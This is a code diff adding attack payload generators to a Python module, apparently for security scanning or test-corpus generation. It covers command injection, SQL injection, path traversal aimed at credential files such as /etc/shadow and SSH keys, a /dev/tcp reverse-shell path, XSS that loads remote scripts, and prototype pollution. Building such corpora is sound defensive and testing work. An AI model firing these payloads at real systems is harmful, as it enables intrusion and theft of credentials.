@@ -77,6 +77,11 @@ CMD_INJECTION: list[Pattern] = [
     lambda r: f"() {{ _; }} >_[$($())] {{ /bin/{r.choice(['id', 'whoami', 'echo ok'])}; }}",
     lambda r: f"() {{ (a)=>\\' sh -c \"{r.choice(['whoami', 'id'])}\"",
     lambda r: f"-d allow_url_include=1 -d auto_prepend_file=php://input",
+    lambda r: f"{_prefix_value(r)};{{cat,/etc/passwd}}",
+    lambda r: f"{_prefix_value(r)};$'\x69\x64'",
+    lambda r: f"{_prefix_value(r)};/???/??t /???/p??s??",
+    lambda r: f"{_prefix_value(r)}\t|\t{r.choice(['id', 'whoami', 'uname -a'])}",
+    lambda r: f"{_prefix_value(r)};base64 -d<<<{base64.b64encode(b'id').decode()}|sh",
 ]
 
 # CLI argument / flag injection (git, tar, curl, wget, sendmail, ffmpeg, ImageMagick, etc.)
@@ -236,6 +241,13 @@ SQLI: list[Pattern] = [
     lambda r: f"{r.randint(1, 999)}/*{_tok(r, 3)}*/OR/*{_tok(r, 3)}*/true",
     lambda r: f"{r.randint(1, 999)} HAVING {r.randint(1, 9)}={r.randint(1, 9)}--",
     lambda r: f"{r.randint(1, 999)}; DROP TABLE {r.choice(['audit_logs', 'sessions', 'accounts'])}--",
+    lambda r: f"{r.choice(['', 'name,', 'id,'])}(CASE WHEN ({r.randint(1,9)}={r.randint(1,9)}) THEN {r.choice(['id', 'name', '1'])} ELSE {r.choice(['price', 'date', '1/0'])} END)",
+    lambda r: f"{_sqlp(r)} AND (SELECT CASE WHEN ({r.randint(1,9)}={r.randint(1,9)}) THEN 1 ELSE 1/(SELECT 0) END)=1{_sqls(r)}",
+    lambda r: f"{r.choice(['', 'sort='])}IIF(1=1,{r.choice(['id','name'])},{r.choice(['price','title'])})",
+    lambda r: f"{_sqlp(r)} AND ELT(1=1,pg_sleep({r.randint(1,5)}),0){_sqls(r)}",
+    lambda r: f"{_sqlp(r)} AND CAST((SELECT version()) AS NUMERIC)=1{_sqls(r)}",
+    lambda r: f"{_sqlp(r)} AND EXP(~(SELECT * FROM (SELECT user())x)){_sqls(r)}",
+    lambda r: f"{r.randint(1,9)}={r.randint(1,9)} AND 2=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB({r.randint(10000000,50000000)}/2))))",
 ]
 
 _METADATA = [
@@ -279,6 +291,32 @@ PATH_TRAVERSAL: list[Pattern] = [
     lambda r: f"/{r.choice(['wp-config.php.bak', 'config.yml.swp', 'docker-compose.yml', '.aws/credentials', '.env.old'])}",
     lambda r: f"php://filter/read=convert.base64-encode/resource={r.choice(['index.php', 'config.php', 'wp-config.php'])}",
     lambda r: f"file:/etc/{r.choice(['passwd', 'hosts', 'shadow'])}",
+    lambda r: r.choice([
+        "/usr/local/apache2/conf/httpd.conf",
+        "/usr/local/etc/nginx/nginx.conf",
+        "/opt/tomcat/conf/tomcat-users.xml",
+        "/var/log/nginx/error.log",
+        "/var/log/apache2/access.log",
+        "/etc/nginx/nginx.conf",
+        "../etc/nginx/nginx.conf",
+        "../../usr/local/apache2/conf/httpd.conf",
+        "../opt/tomcat/conf/tomcat-users.xml",
+        "../../var/log/nginx/error.log",
+        "../var/log/apache2/access.log",
+        "//etc/passwd",
+        "/./etc/shadow",
+        "/root/.ssh/id_rsa",
+        "/proc/self/cmdline",
+        "C:/Windows/System32/drivers/etc/hosts",
+        "C:/boot.ini",
+        "/dev/tcp/198.51.100.9/4444",
+    ]),
+    lambda r: f"/{r.choice(['usr/local', 'opt', 'var/log', 'etc'])}/{_tok(r, 5)}/{r.choice(['httpd.conf', 'nginx.conf', 'php.ini', 'error.log', 'tomcat-users.xml', 'id_rsa'])}",
+    lambda r: r.choice(["..%c0%af", "..%c1%9c", "..%e0%80%af", "..%e0%81%9c", "..%252f", "..%255c", ".%2e/"]) * r.randint(2, 6)
+    + r.choice(["", "etc/passwd", "windows/win.ini", "boot.ini", "windows/system32/drivers/etc/hosts"]),
+    lambda r: f"/{r.choice(['cgi-bin', 'icons', 'static', 'assets'])}/{r.choice(['.%2e/.%2e/.%2e', '.%%32%65/.%%32%65/.%%32%65', '..%2f..%2f..%2f', '....//....//'])}"
+    f"/{r.choice(['etc/passwd', 'etc/nginx/nginx.conf', 'var/log/nginx/error.log', 'Windows/win.ini'])}",
+    lambda r: f"https:{_oast(r)}/cb",
 ]
 
 TEMPLATE_EL: list[Pattern] = [
@@ -393,6 +431,12 @@ XSS: list[Pattern] = [
     lambda r: f"<style>@keyframes {_tok(r, 2)}{{}}</style><{r.choice(['div', 'span', 'section'])} style=animation-name:{_tok(r, 2)} onanimationstart={r.choice(['alert', 'confirm'])}({r.randint(1, 99)})></{r.choice(['div', 'span', 'section'])}>",
     lambda r: f"{r.choice([chr(34)+'>', chr(39)+'>', ''])}<link rel={r.choice(['stylesheet', 'import', 'preload'])} href=//{_oast(r)}/{_tok(r, 5)}.css>",
     lambda r: f"{r.choice([chr(34)+'>', chr(39)+'>', ''])}<base href=//{_oast(r)}/{_tok(r, 4)}/>",
+    lambda r: f"x onpointerrawupdate=import('//{_oast(r)}/{_tok(r, 3)}.js')",
+    lambda r: f"<div popover id=p onbeforetoggle=alert({r.randint(1,99)})>",
+    lambda r: f"<div style=content-visibility:auto oncontentvisibilityautostatechange=alert({r.randint(1,99)})>",
+    lambda r: f"Function('return this')().{r.choice(['alert', 'confirm', 'prompt'])}({r.randint(1,99)})",
+    lambda r: f"jav&#x09;ascript:alert({r.randint(1,99)})",
+    lambda r: f"jav&#x0a;ascript:confirm(document.domain)",
 ]
 
 CRLF_HEADER: list[Pattern] = [
@@ -453,6 +497,11 @@ NOSQL_LDAP_XPATH: list[Pattern] = [
     lambda r: f'{{"$ne":""}}',
     lambda r: f"filter[$regex]=^{_tok(r, 3)}",
     lambda r: f"constructor.prototype.{r.choice(['isAdmin', 'shell', 'polluted'])}=true",
+    lambda r: f'{{"constructor.prototype.{r.choice(["isAdmin", "polluted", "role"])}":true}}',
+    lambda r: f'{{"account.__proto__.{r.choice(["admin", "role"])}":"{r.choice(["admin", "superuser"])}"}}',
+    lambda r: f'{{"class.module.classLoader.DefaultAssertionStatus":true}}',
+    lambda r: f'{{"{r.choice(["user", "pass", "token"])}":{{"$not":{{"$eq":""}}}}}}',
+    lambda r: f'{{"{r.choice(["user", "pass", "email"])}":{{"$nin":[""]}}}}',
 ]
 
 XXE: list[Pattern] = [
